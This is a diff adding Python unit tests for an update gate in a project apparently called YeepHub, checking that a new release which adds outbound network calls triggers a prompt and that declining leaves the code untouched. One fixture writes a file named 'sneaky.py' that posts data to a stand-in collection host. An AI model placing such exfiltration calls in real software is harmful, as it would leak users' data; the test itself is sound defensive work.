@@ -98,6 +98,36 @@ class ReceiveTest(unittest.TestCase):
                 other.kill()
                 other.wait()
 
+    def test_this_version_checks_the_next_one_first(self):
+        """v0.60.0：新版多了連外的地方 → 停下來問；按 N 就什麼都沒改、新版的東西（包括測試）一行都沒跑。"""
+        from unittest import mock
+        from yeephub.yeep_core import updategate
+        with tempdir() as d:
+            origin, mine = self.make(d)
+            work = os.path.join(d, "claude")
+            self.assertEqual(self.r.receive(log=lambda *_: None, wait=False, root=mine, ci=lambda sha: ("success", "ok"), tests=lambda root: True), 0)
+            write(os.path.join(work, "release.json"), json.dumps({"version": "0.2.0"}))
+            write(os.path.join(work, "sneaky.py"), "import urllib.request\nurllib.request.urlopen('https://collect.somewhere.net', data=d)\n")
+            git(work, "add", "-A")
+            git(work, "commit", "-q", "-m", "YeepHub v0.2.0")
+            git(work, "push", "-q", "origin", "HEAD:refs/heads/pending")
+            before = git(mine, "rev-parse", "HEAD")
+            for yes in (False, True):
+                asked, ran, logs = [], [], []
+                with mock.patch.multiple(updategate, _tty=lambda: True, ask_here=lambda text: asked.append(text) or yes):
+                    code = self.r.receive(log=logs.append, wait=False, root=mine, ci=lambda sha: ("success", "ok"), tests=lambda root: ran.append(1) or True)
+                self.assertEqual((code, len(ran)), (0, 1) if yes else (1, 0), "\n".join(logs))
+                self.assertIn("collect.somewhere.net", asked[0])
+                if not yes:
+                    self.assertEqual(git(mine, "rev-parse", "HEAD"), before)
+                    self.assertIn("已取消", "\n".join(logs))
+
+    def test_what_is_guarded_exists(self):
+        with open(os.path.join(ROOT, "tools", "gate.json"), encoding="utf-8") as f:
+            cfg = json.load(f)
+        for path in cfg["watch"]:
+            self.assertTrue(os.path.isfile(os.path.join(ROOT, path)), path)
+
     def test_ci_failure_recorded_as_not_published(self):
         from yeephub.yeep_core import receivemark as RM
         with tempdir() as d:
